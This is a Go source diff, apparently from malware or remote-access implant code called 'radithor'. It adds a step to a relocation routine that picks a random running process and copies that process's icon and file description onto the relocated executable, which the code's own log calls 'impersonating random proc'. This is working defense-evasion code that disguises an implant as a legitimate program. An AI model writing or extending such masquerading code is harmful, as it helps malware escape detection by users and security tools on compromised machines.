@@ -3,10 +3,12 @@ package core_funcs
 import (
 	"os"
 	"path/filepath"
+	"shared/config"
 	"strconv"
 	"strings"
 
 	"radithor/core"
+	"radithor/funcs"
 	"radithor/store"
 	"radithor/utils"
 
@@ -45,6 +47,33 @@ func Relocate(path string, relocatedTo *string, triggerRelocation <-chan struct{
 		return err
 	}
 
+	if config.GetConfigAny[bool](store.RANDOMIZE_NAME_ON_RELOCATION) {
+		randomProc, err := utils.GetRandomRunningProc()
+		if err != nil {
+			core.LogWarning("[Relocate] failed to get random proc - %v", err)
+			goto afterImpersonateRandomProc
+		}
+
+		randomProcPath, err := utils.GetProcFullPathFromPid(randomProc.Pid)
+		if err != nil {
+			core.LogWarning("[Relocate] failed to get path of random proc - %v", err)
+			goto afterImpersonateRandomProc
+		}
+
+		core.LogInfo("[Relocate] impersonating random proc: %s", randomProcPath)
+
+		err = funcs.SetExeFileFileIconFromExeFile(newPath, randomProcPath)
+		if err != nil {
+			core.LogWarning("[Relocate] failed to change icon - %v", err)
+		}
+
+		err = funcs.SetExeFileFileDescriptionFromExeFile(newPath, randomProcPath)
+		if err != nil {
+			core.LogWarning("[Relocate] failed to change description - %v", err)
+		}
+	}
+
+afterImpersonateRandomProc:
 	err = core.RemoveMutex()
 	if err != nil {
 		core.LogWarning("[Relocate] failed to remove mutex - %v", err)
